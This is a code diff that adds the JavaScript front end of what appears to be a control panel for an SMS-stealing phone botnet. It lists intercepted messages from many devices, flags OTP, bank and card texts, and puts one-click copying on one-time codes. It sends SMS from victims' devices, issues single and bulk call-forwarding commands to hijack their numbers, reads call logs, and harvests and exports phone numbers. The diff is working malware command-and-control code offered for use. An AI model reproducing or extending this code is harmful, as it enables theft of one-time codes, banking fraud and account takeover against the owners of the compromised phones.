+                  osc.frequency.exponentialRampToValueAtTime(1320, ctx.currentTime + 0.11);
+                  g.gain.setValueAtTime(0.07, ctx.currentTime);
+                  g.gain.exponentialRampToValueAtTime(0.001, ctx.currentTime + 0.18);
+                  osc.connect(g); g.connect(ctx.destination); osc.start(); osc.stop(ctx.currentTime + 0.19);
+                }
+              } catch {}
+            }
+            D.smsFull = [...fresh, ...D.smsFull].slice(0, 50);
+            D.otpFull = D.smsFull.filter(m => m.is_otp);
+            D.bankFull = D.smsFull.filter(m => m.is_bank && !m.is_ping);
+            D.cardFull = D.smsFull.filter(m => m.is_card && !m.is_ping);
+            document.getElementById('cnt-sms').textContent = D.smsFull.length;
+            document.getElementById('cnt-otp').textContent = D.otpFull.length;
+            if (D.currentView === 'sms') {
+              const el = document.getElementById('sms-list');
+              if (el && el.querySelector('.sms-item')) {
+                el.insertAdjacentHTML('afterbegin', fresh.map(_smsCardHtml).join(''));
+              } else {
+                filterSms();
+              }
+            }
+          }
+        }
+      } catch {}
+    });
+  } catch {}
+}
+
+async function loadSms(fullReload = false) {
+  const lim = Math.min(50, Math.max(1, parseInt(document.getElementById('sms-lim').value || '50', 10)));
+  if (!fullReload && D.deltaSeq > 0 && D.smsFull.length > 0) {
+    try {
+      const dr = await api(`/api/v3/fleet/delta?since=${D.deltaSeq}&limit=${lim}&refresh=true`);
+      if (typeof dr.seq === 'number' && dr.seq > D.deltaSeq) D.deltaSeq = dr.seq;
+      const incoming = (dr.messages || []).filter(m => !isProviderBlocked(m.sender));
+      if (incoming.length) {
+        const seen = new Set(D.smsFull.map(x => `${x.sender}|${x.body}|${x.timestamp}`));
+        const fresh = incoming.filter(x => !seen.has(`${x.sender}|${x.body}|${x.timestamp}`));
+        if (fresh.length) {
+          D.smsFull = [...fresh, ...D.smsFull].slice(0, 50);
+          D.bankFull = D.smsFull.filter(m => m.is_bank && !m.is_ping);
+          D.cardFull = D.smsFull.filter(m => m.is_card && !m.is_ping);
+          D.otpFull = D.smsFull.filter(m => m.is_otp);
+          document.getElementById('cnt-sms').textContent = D.smsFull.length;
+          document.getElementById('cnt-otp').textContent = D.otpFull.length;
+          const el = document.getElementById('sms-list');
+          if (el && el.querySelector('.sms-item')) {
+            el.insertAdjacentHTML('afterbegin', fresh.map(_smsCardHtml).join(''));
+          } else {
+            filterSms();
+          }
+          notify(`+${fresh.length} new SMS`, 'ok');
+        }
+      }
+      return;
+    } catch {}
+  }
+  document.getElementById('sms-list').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  try {
+    const r = await api(`/api/all-sms?limit=${lim}&per_device_limit=50&hide_ping=true`);
+    api('/api/v3/fleet/delta?since=0&limit=50').then(dr => { if (dr && typeof dr.seq === 'number') D.deltaSeq = dr.seq; }).catch(() => {});
+    D.smsFull = (r.messages || []).filter(m => !isProviderBlocked(m.sender)).slice(0, 50);
+    D.bankFull = D.smsFull.filter(m => m.is_bank && !m.is_ping);
+    D.cardFull = D.smsFull.filter(m => m.is_card && !m.is_ping);
+    D.otpFull = D.smsFull.filter(m => m.is_otp);
+    document.getElementById('cnt-sms').textContent = D.smsFull.length;
+    document.getElementById('cnt-otp').textContent = D.otpFull.length;
+    document.getElementById('s-bank').textContent = fmt(D.bankFull.length);
+    document.getElementById('s-card').textContent = fmt(D.cardFull.length);
+    // Populate device filter
+    const devs = [...new Set(D.smsFull.map(m => m.device_name || m.device_id || ''))].filter(Boolean);
+    document.getElementById('sms-dev').innerHTML = '<option value="">All devices</option>' +
+      devs.map(d => `<option value="${esc(d)}">${esc(d)}</option>`).join('');
+    filterSms();
+  } catch (e) { document.getElementById('sms-list').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+function filterSms() {
+  const q = (document.getElementById('sms-q').value || '').toLowerCase();
+  const dev = document.getElementById('sms-dev').value;
+  const type = document.getElementById('sms-type').value;
+  let list = D.smsFull;
+  if (q) list = list.filter(m => (m.sender + m.body + m.otp).toLowerCase().includes(q));
+  if (dev) list = list.filter(m => (m.device_name || m.device_id || '') === dev);
+  if (type === 'otp') list = list.filter(m => m.is_otp);
+  else if (type === 'bank') list = list.filter(m => m.is_bank);
+  else if (type === 'card') list = list.filter(m => m.is_card);
+  renderSmsList(list, 'sms-list');
+}
+
+function smsAvClass(m) {
+  if (m.is_otp) return 'sms-av sms-av-otp';
+  if (m.is_card) return 'sms-av sms-av-card';
+  if (m.is_bank) return 'sms-av sms-av-bank';
+  return 'sms-av';
+}
+function smsAvIcon(m) {
+  if (m.is_otp) return '🔑';
+  if (m.is_card) return '💳';
+  if (m.is_bank) return '🏦';
+  return (m.sender || '?')[0].toUpperCase();
+}
+
+function _smsCardHtml(m) {
+  const safeSender = esc(m.sender || 'Unknown');
+  return `
+    <div class="sms-item">
+      <div class="${smsAvClass(m)}">${smsAvIcon(m)}</div>
+      <div class="sms-body">
+        <div>
+          <span class="sms-from">${safeSender}</span>
+          <span class="sms-dev">· ${esc(m.device_name || m.device_id || '')} · +91${esc(m.device_phone || m.sim0_phone || '')}</span>
+        </div>
+        <div class="sms-tags">
+          ${m.is_otp ? '<span class="b bg">OTP</span>' : ''}
+          ${m.is_bank ? '<span class="b by">BANK</span>' : ''}
+          ${m.is_card ? '<span class="b bk">CARD</span>' : ''}
+          ${m.online ? '<span class="b bb">Online</span>' : ''}
+          <span class="b bgr">${esc(m.network || '')}</span>
+          <button class="btn br2 bxs" style="margin-left:4px" onclick="blockProvider('${safeSender.replace(/'/g, "\'")}')">🚫 Block</button>
+        </div>
+        <div class="sms-txt">${esc(m.body || '')}</div>
+        ${m.is_otp && m.otp ? `
+          <div class="sms-otp-box" onclick="navigator.clipboard.writeText('${esc(m.otp)}');notify('Copied: ${esc(m.otp)}','ok')">
+            <span class="sms-otp-code">${esc(m.otp)}</span>
+            <span class="sms-otp-hint">📋 tap to copy</span>
+          </div>` : ''}
+      </div>
+      <div class="sms-side">
+        <div class="sms-time">${tsAgo(m.timestamp ? new Date(+m.timestamp).toISOString() : '')}</div>
+        <div class="sms-net" style="font-size:9px">${esc(m.host || '')}</div>
+      </div>
+    </div>`;
+}
+
+function renderSmsList(list, elId, limit = 50) {
+  const el = document.getElementById(elId);
+  const filtered = (list || []).filter(m => !isProviderBlocked(m.sender)).slice(0, Math.min(limit, 50));
+  if (!filtered.length) { el.innerHTML = '<div class="empty">No messages</div>'; return; }
+  const tok = (D._smsRenderTok[elId] || 0) + 1;
+  D._smsRenderTok[elId] = tok;
+  // Instant render for the 2 latest SMS
+  const firstTwo = filtered.slice(0, 2);
+  el.innerHTML = firstTwo.map(_smsCardHtml).join('');
+  if (filtered.length <= 2) return;
+  // Progressive gradual loading for the remaining SMS (up to 50)
+  let idx = 2;
+  const step = () => {
+    if (D._smsRenderTok[elId] !== tok) return;
+    const chunk = filtered.slice(idx, idx + 4);
+    if (!chunk.length) return;
+    el.insertAdjacentHTML('beforeend', chunk.map(_smsCardHtml).join(''));
+    idx += chunk.length;
+    if (idx < filtered.length) setTimeout(step, 160);
+  };
+  setTimeout(step, 160);
+}
+
+// ═══════════════════════════════════════════════════════
+// OTP EXTRACTOR
+// ═══════════════════════════════════════════════════════
+async function loadOtp() {
+  document.getElementById('otp-list').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  if (!D.smsFull.length) await loadSms();
+  D.otpFull = D.smsFull.filter(m => m.is_otp && m.otp);
+  const today = new Date().toISOString().slice(0, 10);
+  const todayMs = new Date(today).getTime();
+  const todayCount = D.otpFull.filter(m => +m.timestamp >= todayMs).length;
+  const senderSet = new Set(D.otpFull.map(m => m.sender));
+  document.getElementById('otp-cnt').textContent = fmt(D.otpFull.length);
+  document.getElementById('otp-today').textContent = fmt(todayCount);
+  document.getElementById('otp-senders').textContent = fmt(senderSet.size);
+  const rate = D.smsFull.length ? Math.round(D.otpFull.length / D.smsFull.length * 100) : 0;
+  document.getElementById('otp-rate').textContent = rate + '%';
+  const devs = [...new Set(D.otpFull.map(m => m.device_name || m.device_id || ''))].filter(Boolean);
+  document.getElementById('otp-dev').innerHTML = '<option value="">All devices</option>' +
+    devs.map(d => `<option>${esc(d)}</option>`).join('');
+  renderOtp(D.otpFull);
+}
+
+async function loadLatestOtp() {
+  try {
+    const r = await api('/api/latest-otp?refresh=true');
+    const box = document.getElementById('otp-latest-box');
+    const content = document.getElementById('otp-latest-content');
+    box.style.display = '';
+    if (r.found) {
+      content.innerHTML = `
+        <div style="display:flex;align-items:flex-start;gap:14px;flex-wrap:wrap">
+          <div class="sms-otp-box" onclick="navigator.clipboard.writeText('${esc(r.otp)}');notify('Copied','ok')" style="font-size:14px">
+            <span class="sms-otp-code" style="font-size:28px;letter-spacing:6px">${esc(r.otp)}</span>
+            <span class="sms-otp-hint">📋 copy</span>
+          </div>
+          <div>
+            <div style="font-weight:700">${esc(r.sender)}</div>
+            <div style="font-size:11px;color:var(--tx2);margin-top:3px">${esc(r.device_name || r.device_id)} · +91${esc(r.device_phone || r.sim0_phone || '')}</div>
+            <div style="font-size:11px;color:var(--tx3);margin-top:2px;max-width:380px">${esc(r.body)}</div>
+          </div>
+        </div>`;
+    } else {
+      content.innerHTML = '<div class="empty" style="padding:14px">No OTP SMS found in recent messages</div>';
+    }
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+function filterOtp() {
+  const q = (document.getElementById('otp-q').value || '').toLowerCase();
+  const dev = document.getElementById('otp-dev').value;
+  const ph = (document.getElementById('otp-phone').value || '').replace(/\D/g, '');
+  let list = D.otpFull;
+  if (q) list = list.filter(m => (m.sender + m.otp + m.body).toLowerCase().includes(q));
+  if (dev) list = list.filter(m => (m.device_name || m.device_id || '') === dev);
+  if (ph) list = list.filter(m => (m.device_phone + m.sim0_phone + m.sim1_phone + m.phone_in_sms).includes(ph));
+  renderOtp(list);
+}
+
+function renderOtp(list) {
+  const el = document.getElementById('otp-list');
+  if (!list.length) { el.innerHTML = '<div class="empty">No OTP messages. Ensure /api/all-sms returns messages with is_otp=true.</div>'; return; }
+  el.innerHTML = list.slice(0, 100).map(m => `
+    <div class="sms-item">
+      <div class="sms-av sms-av-otp">🔑</div>
+      <div class="sms-body">
+        <div>
+          <span class="sms-from">${esc(m.sender)}</span>
+          <span class="sms-dev">· ${esc(m.device_name || m.device_id)} · +91${esc(m.device_phone || m.sim0_phone || '')}</span>
+        </div>
+        <div class="sms-txt">${esc(m.body)}</div>
+        <div class="sms-otp-box" onclick="navigator.clipboard.writeText('${esc(m.otp)}');notify('Copied: ${esc(m.otp)}','ok')">
+          <span class="sms-otp-code">${esc(m.otp)}</span>
+          <span class="sms-otp-hint">📋 tap to copy</span>
+        </div>
+      </div>
+      <div class="sms-side">
+        <div class="sms-time">${tsAgo(m.timestamp ? new Date(+m.timestamp).toISOString() : '')}</div>
+        <div class="sms-net">${esc(m.network || '')}</div>
+      </div>
+    </div>`).join('');
+}
+
+// ═══════════════════════════════════════════════════════
+// BANK & CARD
+// ═══════════════════════════════════════════════════════
+let bankMode = 'bank';
+async function loadBank() {
+  if (!D.smsFull.length) await loadSms();
+  D.bankFull = D.smsFull.filter(m => m.is_bank);
+  D.cardFull = D.smsFull.filter(m => m.is_card);
+  document.getElementById('bank-cnt').textContent = fmt(D.bankFull.length);
+  document.getElementById('card-cnt').textContent = fmt(D.cardFull.length);
+  document.getElementById('bank-dev-cnt').textContent = fmt(new Set([...D.bankFull, ...D.cardFull].map(m => m.device_id)).size);
+  renderBankList();
+}
+
+function switchBankTab(mode) {
+  bankMode = mode;
+  document.querySelectorAll('#bank-tabs .tab').forEach((t, i) => t.classList.toggle('on', (i === 0) === (mode === 'bank')));
+  renderBankList();
+}
+
+function renderBankList() {
+  renderSmsList(bankMode === 'bank' ? D.bankFull : D.cardFull, 'bank-list', 150);
+}
+
+// ═══════════════════════════════════════════════════════
+// SEND SMS
+// ═══════════════════════════════════════════════════════
+function populateSsSelect() {
+  const sel = document.getElementById('ss-dev');
+  if (!sel || !D.devices.length) return;
+  sel.innerHTML = '<option value="">Select device…</option>' + D.devices.map(d =>
+    `<option value="${esc(d.raw_id || d.device_key)}">${esc(d.name || d.device_key)} ${d.phone ? '(' + d.phone + ')' : ''}</option>`
+  ).join('');
+}
+
+async function doSendSms() {
+  const device_id = document.getElementById('ss-dev').value;
+  const to = document.getElementById('ss-to').value.replace(/\D/g, '');
+  const message = document.getElementById('ss-body').value.trim();
+  const sim_slot = parseInt(document.getElementById('ss-sim').value) || 0;
+  if (!device_id || to.length < 10 || !message) { notify('Fill device, number and message', 'err'); return; }
+  document.getElementById('ss-out').textContent = 'Sending…';
+  try {
+    const r = await api('/api/send-sms', { method: 'POST', body: JSON.stringify({ device_id, to, message, sim_slot, account: 'all' }) });
+    document.getElementById('ss-out').textContent = `✓ ${r.status || 'Command dispatched to device'}`;
+    notify('SMS command sent', 'ok');
+    D.ssHistory.unshift({ at: new Date().toISOString(), device_id, to, message, status: r.status || 'sent' });
+    document.getElementById('ss-hist').innerHTML = D.ssHistory.slice(0, 20).map(h => `
+      <div class="sms-item">
+        <div class="sms-av" style="font-size:16px">📤</div>
+        <div class="sms-body">
+          <div><span class="sms-from">To: +91${esc(h.to)}</span><span class="sms-dev">· ${esc(h.device_id)}</span></div>
+          <div class="sms-txt">${esc(h.message)}</div>
+        </div>
+        <div class="sms-time">${tsAgo(h.at)}</div>
+      </div>`).join('');
+  } catch (e) { document.getElementById('ss-out').textContent = `✗ ${e.message}`; notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// CALL FORWARDING
+// ═══════════════════════════════════════════════════════
+function initCf() { loadCfStatus(); loadCfHistory(); if (D.devices.length) loadDevices(); }
+
+function toggleCfNum() {
+  document.getElementById('cf-num-wrap').style.display = document.getElementById('cf-action').value === 'ACTIVATE' ? '' : 'none';
+}
+
+async function sendCf() {
+  const device_key = document.getElementById('cf-dev').value;
+  const action = document.getElementById('cf-action').value;
+  const forward_number = document.getElementById('cf-num').value.replace(/\D/g, '');
+  const sim = parseInt(document.querySelector('input[name=cfs]:checked')?.value) || 1;
+  if (!device_key) { notify('Select a device', 'err'); return; }
+  if (action === 'ACTIVATE' && forward_number.length < 10) { notify('Enter valid 10-digit number', 'err'); return; }
+  document.getElementById('cf-out').textContent = `Sending ${action}…`;
+  try {
+    const r = await api('/api/v3/call-forward/command', { method: 'POST', body: JSON.stringify({ device_key, action, forward_number, sim }) });
+    document.getElementById('cf-out').textContent = r.sent
+      ? `✓ Command sent to ${esc(r.host)}${action === 'ACTIVATE' ? ' → ' + forward_number : ''}`
+      : '✗ Not delivered — check Firebase account connection';
+    notify(r.sent ? 'Command sent' : 'Not sent', r.sent ? 'ok' : 'err');
+    if (r.sent) { setTimeout(loadCfStatus, 2000); setTimeout(loadCfHistory, 500); }
+  } catch (e) { document.getElementById('cf-out').textContent = `✗ ${e.message}`; notify(e.message, 'err'); }
+}
+
+async function loadCfStatus() {
+  document.getElementById('cf-status-tbl').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  try {
+    const r = await api('/api/v3/call-forward/status');
+    D.cfStatuses = r.statuses || [];
+    if (!D.cfStatuses.length) { document.getElementById('cf-status-tbl').innerHTML = '<div class="empty">No forwarding data in Firebase</div>'; return; }
+    document.getElementById('cf-status-tbl').innerHTML = `<table>
+      <thead><tr><th>Device</th><th>Host</th><th>Forwarding Status</th><th>Active</th><th></th></tr></thead>
+      <tbody>${D.cfStatuses.map(s => `<tr>
+        <td class="mono" style="font-size:10px">${esc(s.device_key)}</td>
+        <td style="font-size:10px;color:var(--tx3)">${esc(s.host)}</td>
+        <td>${esc(s.status)}</td>
+        <td>${s.active ? '<span class="b bg">Active</span>' : '<span class="b bgr">Inactive</span>'}</td>
+        <td><button class="btn br2 bxs" onclick="deactFwd('${esc(s.device_key)}')">Deactivate</button></td>
+      </tr>`).join('')}</tbody></table>`;
+  } catch (e) { document.getElementById('cf-status-tbl').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+async function deactFwd(k) {
+  try {
+    await api('/api/v3/call-forward/command', { method: 'POST', body: JSON.stringify({ device_key: k, action: 'DEACTIVATE', forward_number: '', sim: 1 }) });
+    notify('Deactivate command sent', 'ok');
+    setTimeout(loadCfStatus, 1500);
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadCfHistory() {
+  try {
+    const r = await api('/api/v3/call-forward/history?limit=25');
+    document.getElementById('cf-hist').innerHTML = (r.history || []).map(h => `
+      <div class="aline">
+        <span class="at">${short(h.issued_at)}</span>
+        <span class="aa">${esc(h.action)}</span>
+        <span class="ad">${esc(h.device_key)} ${h.number ? '→ ' + h.number : ''} SIM${h.sim} · ${esc(h.status)}</span>
+      </div>`).join('') || '<div class="empty">No history</div>';
+  } catch {}
+}
+
+function selectOnline() {
+  D.bulkSel = new Set(D.cfStatuses.map(s => s.device_key));
+  document.getElementById('bulk-info').textContent = `${D.bulkSel.size} devices selected`;
+}
+
+async function sendBulkCf() {
+  if (!D.bulkSel.size) { notify('Select devices first — click "Select Online"', 'err'); return; }
+  const num = document.getElementById('bulk-cf-num').value.replace(/\D/g, '');
+  const action = document.getElementById('bulk-cf-act').value;
+  if (action === 'ACTIVATE' && num.length < 10) { notify('Enter valid target number', 'err'); return; }
+  notify(`Dispatching ${action} to ${D.bulkSel.size} devices…`);
+  try {
+    const r = await api('/api/v3/call-forward/bulk', { method: 'POST', body: JSON.stringify({ device_keys: [...D.bulkSel], forward_number: num, action, sim: 1 }) });
+    notify(`Done: ${r.sent_count}/${r.total} sent`, 'ok');
+    setTimeout(loadCfStatus, 2000);
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// CALL LOG
+// ═══════════════════════════════════════════════════════
+let clAllData = [];
+function initCl() { if (D.devices.length) loadDevices(); }
+
+async function loadCallLog() {
+  const k = document.getElementById('cl-dev').value;
+  const lim = document.getElementById('cl-lim').value;
+  if (!k) return;
+  document.getElementById('cl-list').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  try {
+    const r = await api(`/api/v3/devices/call-log?device_key=${encodeURIComponent(k)}&limit=${lim}`);
+    clAllData = r.call_log || [];
+    const st = r.stats || {};
+    document.getElementById('cl-in').textContent = st.incoming || 0;
+    document.getElementById('cl-out').textContent = st.outgoing || 0;
+    document.getElementById('cl-miss').textContent = st.missed || 0;
+    filterCallLog();
+  } catch (e) { document.getElementById('cl-list').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+function filterCallLog() {
+  const type = document.getElementById('cl-type').value;
+  const list = type ? clAllData.filter(e => e.type === type) : clAllData;
+  const el = document.getElementById('cl-list');
+  if (!list.length) { el.innerHTML = '<div class="empty">No call log data</div>'; return; }
+  el.innerHTML = list.map(e => {
+    const cls = e.type === 'INCOMING' ? 'cl-in' : e.type === 'OUTGOING' ? 'cl-out' : 'cl-miss';
+    const sym = e.type === 'INCOMING' ? '↙' : e.type === 'OUTGOING' ? '↗' : '✕';
+    return `<div class="cl-item">
+      <div class="cl-ic ${cls}">${sym}</div>
+      <div><div class="cl-num">${esc(e.number || 'Unknown')}</div><div class="cl-name">${esc(e.name || '')}</div></div>
+      <div class="cl-r"><div class="cl-dur">${dur(e.duration)}</div><div class="cl-t">${e.time ? new Date(+e.time).toLocaleString() : '—'}</div></div>
+    </div>`;
+  }).join('');
+}
+
+// ═══════════════════════════════════════════════════════
+// CHECKER
+// ═══════════════════════════════════════════════════════
+async function loadServices() {
+  try {
+    const r = await api('/api/services');
+    D.services = r.services || [];
+    const opts = D.services.map(s => `<option value="${esc(s)}">${esc(s)}</option>`).join('');
+    ['chk-svc', 'bulk-svc', 'fresh-svc'].forEach(id => { const el = document.getElementById(id); if (el) el.innerHTML = opts; });
+    loadMatSvcs();
+  } catch {}
+}
+
+async function doCheck() {
+  const svc = document.getElementById('chk-svc').value;
+  const num = document.getElementById('chk-num').value.replace(/\D/g, '');
+  if (!svc || num.length < 10) { notify('Select service and enter valid number', 'err'); return; }
+  document.getElementById('chk-out').textContent = 'Checking…';
+  try {
+    const r = await api('/api/check', { method: 'POST', body: JSON.stringify({ service: svc, number: num }) });
+    document.getElementById('chk-out').innerHTML =
+      `<span class="b ${r.verdict === 'ACTIVE' ? 'bg' : 'br'}">${esc(r.verdict)}</span>
+       ${r.operator ? ' · ' + esc(r.operator) : ''}
+       ${r.in_database ? ' · <span class="b bb">In DB</span>' : ''}
+       ${r.cached ? ' <span style="font-size:10px;color:var(--tx3)">cached</span>' : ''}`;
+    notify(`${num}: ${r.verdict}`, r.verdict === 'ACTIVE' ? 'ok' : 'warn');
+    loadCheckHistory();
+  } catch (e) { document.getElementById('chk-out').textContent = `✗ ${e.message}`; }
+}
+
+async function doBulkCheck() {
+  const svc = document.getElementById('bulk-svc').value;
+  const nums = document.getElementById('bulk-nums').value.split(/[\n,]+/).map(n => n.replace(/\D/g, '')).filter(n => n.length >= 10);
+  if (!svc || !nums.length) { notify('Select service and add numbers', 'err'); return; }
+  notify(`Queuing ${nums.length} numbers…`);
+  try {
+    await api('/api/check/bulk', { method: 'POST', body: JSON.stringify({ service: svc, numbers: nums }) });
+    notify('Bulk check queued', 'ok');
+    setTimeout(loadCheckHistory, 3500);
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function doTelecom() {
+  const num = document.getElementById('chk-num').value.replace(/\D/g, '');
+  if (num.length < 10) { notify('Enter a number first', 'err'); return; }
+  try {
+    const r = await api(`/api/v3/telecom/batch-lookup?numbers=${encodeURIComponent(num)}`);
+    const info = r.results?.[0] || {};
+    document.getElementById('chk-out').innerHTML =
+      `<span class="b bc">📡 HLR</span> ${esc(info.operator || '—')} · ${esc(info.circle || '—')} · prefix: ${esc(info.prefix || num.slice(0, 4))}`;
+  } catch (e) { document.getElementById('chk-out').textContent = `✗ ${e.message}`; }
+}
+
+async function loadCheckHistory() {
+  try {
+    const r = await api('/api/checks/history?limit=35');
+    const rows = r.rows || r || [];
+    document.getElementById('chk-tbody').innerHTML = rows.map(c => `<tr>
+      <td>${esc(c.service)}</td>
+      <td class="mono" style="font-weight:600">+91${esc(c.number)}</td>
+      <td><span class="b ${c.verdict === 'ACTIVE' ? 'bg' : 'br'}">${esc(c.verdict)}</span></td>
+      <td style="color:var(--tx2)">${esc(c.operator || '—')}</td>
+      <td>${c.is_registered != null ? (c.is_registered ? '<span class="b bg">✓</span>' : '<span class="b br">✗</span>') : '—'}</td>
+      <td>${c.cached ? '<span class="b bgr">cached</span>' : '<span class="b bb">live</span>'}</td>
+      <td style="color:var(--tx4);font-size:10px">${short(c.checked_at)}</td>
+    </tr>`).join('');
+  } catch {}
+}
+
+// ═══════════════════════════════════════════════════════
+// MATRIX
+// ═══════════════════════════════════════════════════════
+function loadMatSvcs() {
+  const el = document.getElementById('mat-svcs');
+  if (!el) return;
+  el.innerHTML = D.services.map(s => `
+    <label style="display:flex;align-items:center;gap:5px;cursor:pointer;font-size:11px;padding:3px 8px;border-radius:5px;border:1px solid var(--s1);background:var(--s0)">
+      <input type="checkbox" value="${esc(s)}" ${D.matSelSvcs.has(s) ? 'checked' : ''}
+        onchange="${D.matSelSvcs[this.checked ? 'add' : 'delete']?.(this.value)}" 
+        onclick="if(this.checked)D.matSelSvcs.add(this.value);else D.matSelSvcs.delete(this.value)"> ${esc(s)}
+    </label>`).join('');
+}
+function matAll() { D.services.forEach(s => D.matSelSvcs.add(s)); loadMatSvcs(); }
+function matNone() { D.matSelSvcs.clear(); loadMatSvcs(); }
+
+async function runMatrix() {
+  const nums = document.getElementById('mat-nums').value.split('\n').map(n => n.replace(/\D/g, '')).filter(n => n.length >= 10);
+  const svcs = [...D.matSelSvcs];
+  if (!nums.length || !svcs.length) { notify('Add numbers and select services', 'err'); return; }
+  document.getElementById('mat-out').innerHTML = '<div class="loader"><div class="spin"></div><span>Running matrix…</span></div>';
+  try {
+    const r = await api('/api/check/matrix', { method: 'POST', body: JSON.stringify({ services: svcs, numbers: nums }) });
+    const { matrix, services: rs, numbers: rn, summary } = r;
+    document.getElementById('mat-out').innerHTML = `
+      <div class="g4 mb">
+        <div class="st st-b"><div class="sl">Total Cells</div><div class="sv">${summary.total_cells}</div></div>
+        <div class="st st-g"><div class="sl">Active</div><div class="sv" style="color:var(--green)">${summary.active}</div></div>
+        <div class="st st-r"><div class="sl">Empty</div><div class="sv" style="color:var(--red)">${summary.empty}</div></div>
+        <div class="st st-y"><div class="sl">Unknown</div><div class="sv">${summary.unknown}</div></div>
+      </div>
+      <div class="tbl"><table class="mat-tbl">
+        <thead><tr><th>Number ↓ / Service →</th>${rs.map(s => `<th style="font-size:9px">${esc(s)}</th>`).join('')}</tr></thead>
+        <tbody>${rn.map(num => `<tr>
+          <td class="mono" style="font-weight:700;text-align:left">+91${esc(num)}</td>
+          ${rs.map(s => {
+            const c = matrix[num]?.[s] || {};
+            const cls = c.verdict === 'ACTIVE' ? 'mact' : c.verdict === 'EMPTY' ? 'memp' : 'merr';
+            return `<td title="${esc(c.operator || '')}">${c.verdict ? `<span class="${cls}">${c.verdict}${c.cached ? '•' : ''}</span>` : '—'}</td>`;
+          }).join('')}
+        </tr>`).join('')}</tbody></table></div>`;
+  } catch (e) { document.getElementById('mat-out').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+// ═══════════════════════════════════════════════════════
+// ALL NUMBERS
+// ═══════════════════════════════════════════════════════
+let allNums = [];
+async function loadNumbers() {
+  document.getElementById('num-tbl').innerHTML = '<div class="loader"><div class="spin"></div></div>';
+  try {
+    const r = await api('/api/all-numbers');
+    allNums = r.numbers || r || [];
+    document.getElementById('num-total').textContent = fmt(allNums.length);
+    document.getElementById('num-verified').textContent = fmt(allNums.filter(n => n.verified).length);
+    document.getElementById('num-online').textContent = fmt(allNums.filter(n => n.online).length);
+    filterNumbers();
+  } catch (e) { document.getElementById('num-tbl').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+function filterNumbers() {
+  const q = (document.getElementById('num-q').value || '').toLowerCase();
+  const verOnly = document.getElementById('tg-num-ver').classList.contains('on');
+  const opOnly = document.getElementById('tg-num-op')?.classList.contains('on');
+  let list = allNums;
+  if (q) list = list.filter(n => (n.number + n.device_name + n.network + (n.source || '')).toLowerCase().includes(q));
+  if (verOnly) list = list.filter(n => n.verified);
+  if (opOnly) list = list.filter(n => String(n.source || '').toUpperCase() === 'OPERATOR_SMS');
+  const el = document.getElementById('num-tbl');
+  if (!list.length) { el.innerHTML = '<div class="empty">No numbers</div>'; return; }
+  el.innerHTML = `<table>
+    <thead><tr><th>Number</th><th>E.164</th><th>Device</th><th>SIM</th><th>Network</th><th>Verified</th><th>Online</th><th>Source</th></tr></thead>
+    <tbody>${list.slice(0, 300).map(n => `<tr>
+      <td class="mono" style="font-weight:700">${esc(n.number)}</td>
+      <td class="mono" style="color:var(--tx2)">+91${esc(n.number)}</td>
+      <td>${esc(n.device_name || n.device_id || '—')}</td>
+      <td>${n.sim_slot != null ? `<span class="b bc">SIM ${n.sim_slot}</span>` : '—'}</td>
+      <td style="color:var(--tx2)">${esc(n.network || '—')}</td>
+      <td>${n.verified ? '<span class="b bg">✓ Verified</span>' : '<span class="b bgr">No</span>'}</td>
+      <td>${n.online ? '<span class="b bg">●</span>' : '<span class="b bgr">●</span>'}</td>
+      <td style="font-size:10px;color:var(--tx3)">${esc(n.source || '—')}</td>
+    </tr>`).join('')}</tbody></table>`;
+}
+
+function exportNumbers() {
+  const rows = allNums.map(n => `${n.number},+91${n.number},${n.device_name || ''},${n.verified ? 'yes' : 'no'},${n.online ? 'online' : 'offline'},${n.network || ''},${n.source || ''}`);
+  const blob = new Blob(['number,e164,device,verified,status,network,source\n' + rows.join('\n')], { type: 'text/csv' });
+  const a = document.createElement('a'); a.href = URL.createObjectURL(blob); a.download = 'all_numbers.csv'; a.click();
+}
+
+// ═══════════════════════════════════════════════════════
+// FRESH NUMBERS
+// ═══════════════════════════════════════════════════════
+function loadFreshSvcs() {
+  const el = document.getElementById('fresh-svc');
+  if (el && D.services.length) el.innerHTML = D.services.map(s => `<option>${esc(s)}</option>`).join('');
+}
+
+async function loadFresh() {
+  const svc = document.getElementById('fresh-svc').value;
+  const max = document.getElementById('fresh-max').value;
+  const online = document.getElementById('tg-fresh-on').classList.contains('on');
+  if (!svc) { notify('Select service', 'err'); return; }
+  document.getElementById('fresh-out').innerHTML = '<div class="loader"><div class="spin"></div><span>Scanning for fresh numbers…</span></div>';
+  try {
+    const r = await api(`/api/check/find-fresh?service=${encodeURIComponent(svc)}&max_checks=${max}&online_only=${online}`);
+    const nums = r.fresh || r.results || r.numbers || [];
+    if (!nums.length) { document.getElementById('fresh-out').innerHTML = '<div class="empty">No fresh numbers — all online numbers already checked for this service</div>'; return; }
+    document.getElementById('fresh-out').innerHTML = `
+      <div style="font-size:11px;color:var(--tx2);margin-bottom:10px">Found ${nums.length} fresh numbers for <strong>${esc(svc)}</strong></div>
+      <div class="tbl"><table>
+        <thead><tr><th>Number</th><th>Device</th><th>SIM</th><th>Network</th><th>Verified</th><th>Online</th><th></th></tr></thead>
+        <tbody>${nums.map(n => `<tr>
+          <td class="mono" style="font-weight:700">+91${esc(n.number)}</td>
+          <td>${esc(n.device_name || n.device_id || '—')}</td>
+          <td>${n.sim_slot != null ? 'SIM ' + n.sim_slot : '—'}</td>
+          <td style="color:var(--tx2)">${esc(n.network || '—')}</td>
+          <td>${n.verified ? '<span class="b bg">✓</span>' : '<span class="b bgr">✗</span>'}</td>
+          <td>${n.online ? '<span class="b bg">●</span>' : '<span class="b bgr">●</span>'}</td>
